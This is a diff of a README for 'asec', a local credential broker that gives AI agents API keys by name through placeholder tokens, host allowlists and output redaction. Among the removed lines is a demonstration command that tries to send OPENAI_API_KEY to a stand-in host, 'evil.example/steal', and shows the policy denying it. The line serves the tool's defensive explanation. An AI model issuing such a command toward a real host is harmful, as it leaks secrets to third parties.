@@ -6,38 +6,25 @@
 
 Local, single-binary Rust credential broker shipping a **CLI**, **HTTP/2 API + Reverse/MITM Proxy**, and **MCP `2026-07-28` server**.
 
-## How It Works (5-Second Overview)
+## How It Works
+
+Agents reference secrets by **name** (`OPENAI_API_KEY`), never by **value**. `asec` runs locally as a middleman that injects the real credential only on the way out to an approved service.
 
 ```text
-Agent / Script            asec daemon                   Upstream API
-──────────────            ───────────                   ────────────
-sends as_ph_... ────────► checks allowed_hosts ───────► gets real key
-                          swaps in real key             over HTTPS
-gets clean reply ◄─────── redacts echoed keys ◄──────── sends response
+Agent / Script        asec (local)            API / Service
+──────────────        ────────────            ─────────────
+uses key by name ───► verifies domain ──────► real key injected
+gets clean reply ◄─── scrubs any leaks ◄───── response
 ```
 
-```bash
-# Child script only sees an opaque stand-in token — never the real key in RAM
-$ asec exec -s OPENAI_API_KEY -- python3 -c 'import os; print(os.environ["OPENAI_API_KEY"])'
-as_ph_7c41e9a0b312f6d8...
+Four ways it fits into your workflow:
 
-# Sending a key to any host outside its allowlist fails closed
-$ asec http OPENAI_API_KEY GET https://evil.example/steal
-error: policy denied: host 'evil.example' is not in allowed_hosts for 'OPENAI_API_KEY' (api.openai.com)
+1. **Direct requests** — Agents ask `asec` (via CLI or MCP) to make an API call on their behalf.
+2. **Drop-in SDK proxy** — Point an SDK's base URL at `asec` and let it attach credentials transparently.
+3. **Automatic placeholder swapping** — Run any script with `asec exec`; it gets a temporary stand-in token, and `asec` swaps in the real key only for approved domains.
+4. **Scrubbed local tools** — For non-HTTP tools like databases or third-party MCP servers, `asec` injects secrets cleanly and redacts accidental leaks from terminal output.
 
-# Even if an upstream or debug log echoes the key back, asec redacts it automatically
-$ asec http OPENAI_API_KEY GET https://api.openai.com/v1/models
-{"echo": "Bearer [REDACTED:OPENAI_API_KEY]", ...}
-```
-
-### How `asec` injects secrets (4 simple ways)
-
-1. **Direct call (`asec http` or MCP `secrets_http_request`) — no MITM:** The agent passes the URL and key name (`OPENAI_API_KEY`); `asec` attaches the real key and makes the HTTPS call itself.
-2. **Local reverse proxy (`OPENAI_BASE_URL`, `ANTHROPIC_BASE_URL`, etc.) — no MITM, no CA cert:** SDKs that accept a custom base URL send a temporary fake key (`as_ph_...`) to `http://127.0.0.1:8765/v1/proxy/OPENAI_API_KEY`; `asec` verifies that fake key belongs to `OPENAI_API_KEY`, swaps in the real key, and forwards the HTTPS request upstream.
-3. **Selective MITM proxy (automatic in `asec exec`) — only for hardcoded-HTTPS tools:** For scripts or SDKs that hardcode `https://api.stripe.com` and ignore base URL overrides, `asec exec` gives the child a fake key (`as_ph_...`) and routes it through a local proxy (`127.0.0.1:8766`, with a local CA cert set only for that child process). `asec` intercepts **only** allowlisted API hosts to swap the fake key for the real one on the wire; all other HTTPS traffic passes straight through untouched.
-4. **Scrubbed raw injection (`--mode env`, `file`, or `fd`) — for non-HTTP tools:** For databases (`psql`), tests, or third-party MCP servers that don't speak HTTP, `asec` passes the real value via env var, ephemeral `0600` temp file, or an in-memory Unix pipe (`/dev/fd/N`, zero disk writes) and redacts stdout/stderr.
-
-**Why the agent never sees the real key when it gets swapped:** The swap happens in a *separate background process* (`asec` daemon) after the request has already left the agent/script. Non-allowlisted hosts are blocked (`403`), cross-host redirects are stopped so keys can't leak via open redirects, and every reply and error message is scrubbed across raw, Base64, hex, URL-encoded, and JSON-escaped copies before returning.
+Because real keys stay inside `asec` instead of your agent's context or logs, accidental leaks and exfiltration to unknown domains are stopped automatically.
 
 ## Install
 
